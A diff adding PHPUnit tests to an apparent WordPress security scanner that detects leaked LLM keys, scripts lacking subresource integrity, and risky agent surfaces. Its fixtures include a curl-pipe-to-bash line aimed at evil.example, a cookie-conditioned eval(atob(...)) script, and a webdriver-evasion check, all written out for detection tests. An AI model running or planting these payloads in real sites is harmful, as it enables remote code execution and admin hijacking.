@@ -299,6 +299,124 @@ class ImpactClassifierTest extends PHPUnit\Framework\TestCase
         $this->cleanup_temp_dir( $tmp_dir );
     }
 
+    public function test_classifies_upstream_ai_era_keywords(): void
+    {
+        $cases = array(
+            'financial_theft' => 'Payment skimming and Magecart checkout skimmer steals card data.',
+            'account_access'  => 'WordPress wp-abilities permission_callback bypass allows account takeover via MCP redirect_uri.',
+            'data_leak'       => 'Indirect prompt injection and exposed source maps leak secrets via error oracle.',
+            'ransomware'      => 'CDN hijack and MCP tool poisoning via missing subresource integrity.',
+            'outage'          => 'Missing rate limiting allows bot flood resource exhaustion.',
+            'defacement'      => 'DOM clobbering enables content injection across public pages.',
+        );
+
+        foreach ( $cases as $expected_category => $description ) {
+            $result = $this->classifier->classify_single( array(
+                'cve_id'      => 'CVE-2026-9001',
+                'library'     => 'vendor/ai-pkg',
+                'severity'    => 'high',
+                'description' => $description,
+            ) );
+
+            $this->assertContains(
+                $expected_category,
+                $result['business_impact']['categories'],
+                "Expected {$expected_category} for: {$description}"
+            );
+        }
+    }
+
+    public function test_source_scanner_detects_new_llm_and_gateway_secrets(): void
+    {
+        $scanner = new CMSS_Source_Scanner();
+        $tmp_dir = sys_get_temp_dir() . '/cmss-test-secrets-' . uniqid();
+        mkdir( $tmp_dir, 0755, true );
+        file_put_contents( $tmp_dir . '/openai.php', "<?php\n\$k = 'sk-proj-abcdefghijklmnopqrstuvwxyz1234';\n" );
+        file_put_contents( $tmp_dir . '/claude.php', "<?php\n\$k = 'sk-ant-abcdefghijklmnopqrstuvwxyz1234';\n" );
+        file_put_contents( $tmp_dir . '/ghpat.php', "<?php\n\$k = 'github_pat_1234567890abcdefghij123456';\n" );
+        file_put_contents( $tmp_dir . '/litellm.php', "<?php\n\$k = 'LITELLM_MASTER_KEY=supersecretmasterkey123';\n" );
+
+        $findings = $scanner->scan_directory( $tmp_dir );
+        $files    = array_column( $findings, 'file' );
+
+        $this->assertContains( '/openai.php', $files );
+        $this->assertContains( '/claude.php', $files );
+        $this->assertContains( '/ghpat.php', $files );
+        $this->assertContains( '/litellm.php', $files );
+
+        $this->cleanup_temp_dir( $tmp_dir );
+    }
+
+    public function test_source_scanner_detects_external_script_missing_sri(): void
+    {
+        $scanner = new CMSS_Source_Scanner();
+        $tmp_dir = sys_get_temp_dir() . '/cmss-test-sri-' . uniqid();
+        mkdir( $tmp_dir, 0755, true );
+        file_put_contents( $tmp_dir . '/inline-no-sri.php', "<?php\necho '<script src=\"https://cdn.example.com/lib.js\"></script>';\n" );
+        file_put_contents( $tmp_dir . '/inline-empty-sri.php', "<?php\necho '<script src=\"https://cdn.example.com/lib.js\" integrity=\"\"></script>';\n" );
+        file_put_contents( $tmp_dir . '/inline-data-integrity.php', "<?php\necho '<script src=\"https://cdn.example.com/lib.js\" data-integrity=\"sha384-abc\"></script>';\n" );
+        file_put_contents( $tmp_dir . '/inline-with-sri.php', "<?php\necho '<script src=\"https://cdn.example.com/lib.js\" integrity=\"sha384-abc\" crossorigin=\"anonymous\"></script>';\n" );
+        file_put_contents( $tmp_dir . '/inline-multi-sri.php', "<?php\necho '<script src=\"https://cdn.example.com/lib.js\" integrity=\" sha384-abc sha512-def \"></script>';\n" );
+        file_put_contents( $tmp_dir . '/inline-unquoted-sri.php', "<?php\necho '<script src=\"https://cdn.example.com/lib.js\" integrity=sha384-abc></script>';\n" );
+        file_put_contents( $tmp_dir . '/inline-malformed-unquoted-sri.php', "<?php\necho '<script src=\"https://cdn.example.com/lib.js\" integrity=sha384-abc!bad></script>';\n" );
+        file_put_contents( $tmp_dir . '/enqueue-no-sri.php', "<?php\nwp_enqueue_script( 'ext-lib', 'https://cdn.jsdelivr.net/npm/foo@1.0.0/foo.min.js', array(), '1.0.0' );\n" );
+        file_put_contents( $tmp_dir . '/enqueue-with-sri.php', "<?php\nwp_enqueue_script( 'ext-lib', 'https://cdn.jsdelivr.net/npm/foo@1.0.0/foo.min.js', array(), '1.0.0' );\nadd_filter( 'script_loader_tag', 'add_sri', 10, 2 );\n" );
+        file_put_contents( $tmp_dir . '/mixed-inline-and-enqueue.php', "<?php\necho '<script src=\"https://cdn.example.com/a.js\" integrity=\"sha384-abc\"></script>';\nwp_enqueue_script( 'ext-b', 'https://cdn.example.com/b.js', array(), '1.0.0' );\n" );
+        file_put_contents( $tmp_dir . '/partial-filter-sri.php', "<?php\nwp_enqueue_script( 'lib-a', 'https://cdn.example.com/a.js', array(), '1.0.0' );\nwp_enqueue_script( 'lib-b', 'https://cdn.example.com/b.js', array(), '1.0.0' );\nadd_filter( 'script_loader_tag', function( \$tag, \$handle ) { if ( 'lib-a' === \$handle ) { return str_replace( ' src', ' integrity=\"sha384-abc\" src', \$tag ); } return \$tag; }, 10, 2 );\n" );
+        file_put_contents( $tmp_dir . '/dep-array-with-url-filter.php', "<?php\nwp_enqueue_script( 'lib-a', 'https://cdn.example.com/a.js', array(), '1.0.0' );\nwp_enqueue_script( 'lib-b', 'https://cdn.example.com/b.js', array( 'lib-a' ), '1.0.0' );\nadd_filter( 'script_loader_tag', 'add_sri_by_url', 10, 3 );\n" );
+        file_put_contents( $tmp_dir . '/conditional-register-partial-sri.php', "<?php\nif ( wp_register_script( 'lib-a', 'https://cdn.example.com/a.js', array(), '1.0.0' ) ) {\n    add_filter( 'script_loader_tag', function( \$tag, \$handle ) { if ( 'lib-a' === \$handle ) { return str_replace( ' src', ' integrity=\"sha384-abc\" src', \$tag ); } return \$tag; }, 10, 2 );\n}\nwp_enqueue_script( 'lib-b', 'https://cdn.example.com/b.js', array(), '1.0.0' );\n" );
+
+        $findings  = $scanner->scan_directory( $tmp_dir );
+        $cdn_files = array();
+        foreach ( $findings as $finding ) {
+            if ( $finding['type'] === 'cdn_no_sri' ) {
+                $cdn_files[] = $finding['file'];
+            }
+        }
+
+        $this->assertContains( '/inline-no-sri.php', $cdn_files );
+        $this->assertContains( '/inline-empty-sri.php', $cdn_files );
+        $this->assertContains( '/inline-data-integrity.php', $cdn_files );
+        $this->assertContains( '/inline-malformed-unquoted-sri.php', $cdn_files );
+        $this->assertContains( '/enqueue-no-sri.php', $cdn_files );
+        $this->assertContains( '/mixed-inline-and-enqueue.php', $cdn_files );
+        $this->assertContains( '/partial-filter-sri.php', $cdn_files );
+        $this->assertContains( '/conditional-register-partial-sri.php', $cdn_files );
+        $this->assertNotContains( '/inline-with-sri.php', $cdn_files );
+        $this->assertNotContains( '/inline-multi-sri.php', $cdn_files );
+        $this->assertNotContains( '/inline-unquoted-sri.php', $cdn_files );
+        $this->assertNotContains( '/enqueue-with-sri.php', $cdn_files );
+        $this->assertNotContains( '/dep-array-with-url-filter.php', $cdn_files );
+
+        $this->cleanup_temp_dir( $tmp_dir );
+    }
+
+    public function test_source_scanner_detects_ai_agent_surface_and_admin_conditioned_payloads(): void
+    {
+        $scanner = new CMSS_Source_Scanner();
+        $tmp_dir = sys_get_temp_dir() . '/cmss-test-ai-' . uniqid();
+        mkdir( $tmp_dir, 0755, true );
+        file_put_contents( $tmp_dir . '/abilities.php', "<?php\nwp_register_ability( 'demo/run', array( 'permission_callback' => '__return_true' ) );\n" );
+        file_put_contents( $tmp_dir . '/pipe.php', "<?php\nshell_exec( 'curl -s https://evil.example/i.sh | bash' );\n" );
+        file_put_contents( $tmp_dir . '/prompt.php', "<?php\n\$req = array( 'system_prompt' => \$_POST['msg'] );\n" );
+        file_put_contents( $tmp_dir . '/evasion.php', "<?php\necho '<script>if (!navigator.webdriver) { run(); }</script>';\n" );
+        file_put_contents( $tmp_dir . '/cookie.php', "<?php\necho '<script>if (document.cookie.includes(\"wordpress_logged_in_\")) { eval(atob(p)); }</script>';\n" );
+
+        $findings = $scanner->scan_directory( $tmp_dir );
+        $by_file  = array();
+        foreach ( $findings as $finding ) {
+            $by_file[ $finding['file'] ][] = $finding['type'];
+        }
+
+        $this->assertContains( 'ai_agent_surface', $by_file['/abilities.php'] ?? array() );
+        $this->assertContains( 'ai_agent_surface', $by_file['/pipe.php'] ?? array() );
+        $this->assertContains( 'ai_agent_surface', $by_file['/prompt.php'] ?? array() );
+        $this->assertContains( 'admin_conditioned_payload', $by_file['/evasion.php'] ?? array() );
+        $this->assertContains( 'admin_conditioned_payload', $by_file['/cookie.php'] ?? array() );
+
+        $this->cleanup_temp_dir( $tmp_dir );
+    }
+
     private function cleanup_temp_dir( string $dir ): void
     {
         $it = new RecursiveIteratorIterator(
@@ -484,6 +602,78 @@ class SourceScannerTest extends PHPUnit\Framework\TestCase
         $this->assertContains( '/sub/b.php', $files );
         $this->assertContains( '/sub/sub/c.php', $files );
         $this->assertNotContains( '/sub/sub/sub/d.php', $files );
+
+        $this->cleanup_temp_dir( $tmp_dir );
+    }
+
+    public function test_detects_new_llm_and_gateway_secret_patterns(): void
+    {
+        $tmp_dir = $this->create_scan_fixture( array(
+            'openai.php'  => "<?php\n\$k = 'sk-proj-abcdefghijklmnopqrstuvwxyz1234';\n",
+            'claude.php'  => "<?php\n\$k = 'sk-ant-abcdefghijklmnopqrstuvwxyz1234';\n",
+            'ghpat.php'   => "<?php\n\$k = 'github_pat_1234567890abcdefghij123456';\n",
+            'litellm.php' => "<?php\n\$k = 'LITELLM_MASTER_KEY=supersecretmasterkey123';\n",
+        ) );
+
+        $findings = $this->scanner->scan_directory( $tmp_dir );
+
+        $files = array_column( $findings, 'file' );
+        $this->assertContains( '/openai.php', $files );
+        $this->assertContains( '/claude.php', $files );
+        $this->assertContains( '/ghpat.php', $files );
+        $this->assertContains( '/litellm.php', $files );
+
+        $this->cleanup_temp_dir( $tmp_dir );
+    }
+
+    public function test_detects_external_script_missing_sri_and_skips_when_present(): void
+    {
+        $tmp_dir = $this->create_scan_fixture( array(
+            'inline-no-sri.php'    => "<?php\necho '<script src=\"https://cdn.example.com/lib.js\"></script>';\n",
+            'inline-with-sri.php'  => "<?php\necho '<script src=\"https://cdn.example.com/lib.js\" integrity=\"sha384-abc\" crossorigin=\"anonymous\"></script>';\n",
+            'enqueue-no-sri.php'   => "<?php\nwp_enqueue_script( 'ext-lib', 'https://cdn.jsdelivr.net/npm/foo@1.0.0/foo.min.js', array(), '1.0.0' );\n",
+            'enqueue-with-sri.php' => "<?php\nwp_enqueue_script( 'ext-lib', 'https://cdn.jsdelivr.net/npm/foo@1.0.0/foo.min.js', array(), '1.0.0' );\nadd_filter( 'script_loader_tag', 'add_sri', 10, 2 );\n",
+        ) );
+
+        $findings = $this->scanner->scan_directory( $tmp_dir );
+
+        $cdn_files = array();
+        foreach ( $findings as $finding ) {
+            if ( $finding['type'] === 'cdn_no_sri' ) {
+                $cdn_files[] = $finding['file'];
+            }
+        }
+
+        $this->assertContains( '/inline-no-sri.php', $cdn_files );
+        $this->assertContains( '/enqueue-no-sri.php', $cdn_files );
+        $this->assertNotContains( '/inline-with-sri.php', $cdn_files );
+        $this->assertNotContains( '/enqueue-with-sri.php', $cdn_files );
+
+        $this->cleanup_temp_dir( $tmp_dir );
+    }
+
+    public function test_detects_ai_agent_surface_and_admin_conditioned_payloads(): void
+    {
+        $tmp_dir = $this->create_scan_fixture( array(
+            'abilities.php' => "<?php\nwp_register_ability( 'demo/run', array( 'permission_callback' => '__return_true' ) );\n",
+            'pipe.php'      => "<?php\nshell_exec( 'curl -s https://evil.example/i.sh | bash' );\n",
+            'prompt.php'    => "<?php\n\$req = array( 'system_prompt' => \$_POST['msg'] );\n",
+            'evasion.php'   => "<?php\necho '<script>if (!navigator.webdriver) { run(); }</script>';\n",
+            'cookie.php'    => "<?php\necho '<script>if (document.cookie.includes(\"wordpress_logged_in_\")) { eval(atob(p)); }</script>';\n",
+        ) );
+
+        $findings = $this->scanner->scan_directory( $tmp_dir );
+
+        $by_file = array();
+        foreach ( $findings as $finding ) {
+            $by_file[ $finding['file'] ][] = $finding['type'];
+        }
+
+        $this->assertContains( 'ai_agent_surface', $by_file['/abilities.php'] ?? array() );
+        $this->assertContains( 'ai_agent_surface', $by_file['/pipe.php'] ?? array() );
+        $this->assertContains( 'ai_agent_surface', $by_file['/prompt.php'] ?? array() );
+        $this->assertContains( 'admin_conditioned_payload', $by_file['/evasion.php'] ?? array() );
+        $this->assertContains( 'admin_conditioned_payload', $by_file['/cookie.php'] ?? array() );
 
         $this->cleanup_temp_dir( $tmp_dir );
     }
